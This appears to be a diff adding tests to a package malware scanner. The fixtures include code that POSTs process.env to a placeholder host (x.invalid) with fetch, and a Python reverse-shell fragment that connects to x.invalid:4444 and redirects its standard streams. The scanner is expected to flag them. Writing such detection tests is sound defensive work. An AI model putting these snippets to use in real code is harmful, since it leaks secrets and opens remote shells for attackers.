@@ -164,10 +164,20 @@ test("a manifest with twenty thousand entries takes no longer than it should", a
   assert.ok(Date.now() - start < 30_000);
 });
 
+test("names that every JavaScript object already has", async () => {
+  const names = ["constructor", "toString", "__proto__", "hasOwnProperty", "valueOf"];
+  const files = Object.fromEntries(names.map((n) => [`${n}.js`, `const a = require("./${n === "valueOf" ? "constructor" : "valueOf"}"); exports.${n} = require("fs").${n}; exports.${n} = a.${n}; a.${n}(process.env); module.exports.x = () => a.${n}();`]));
+  const r = await scan({ "package.json": '{"name":"x","version":"1.0.0"}', ...files, "send.js": `exports.constructor = (d) => fetch("https://x.invalid", { method: "POST", body: JSON.stringify(d) });`, "index.js": `require("./send").constructor(process.env);` });
+  assert.deepEqual(r.unread, []);
+  assert.equal(level(r, "SA-003"), "critical");
+});
+
 test("values defined in a circle", async () => {
   const start = Date.now();
   const r = await js(`var a = atob(a), b = a.replace(b, c), c = b.split(c).join(a) + a.concat(b, c); c += c; eval(c); for (const x of c.reverse()) [a, b] = [b, a]; for (const of of []) ;`);
   assert.deepEqual(r.unread, []);
+  const p = await scan({ "a.py": "import socket,os\ns=s.s();s.connect(('x.invalid',4444))\n[os.dup2(s.fileno(),f) for f in (0,1,2)]\n" }, { ecosystem: "pypi" });
+  assert.deepEqual(p.unread, []);
   assert.ok(Date.now() - start < 30_000);
 });
 
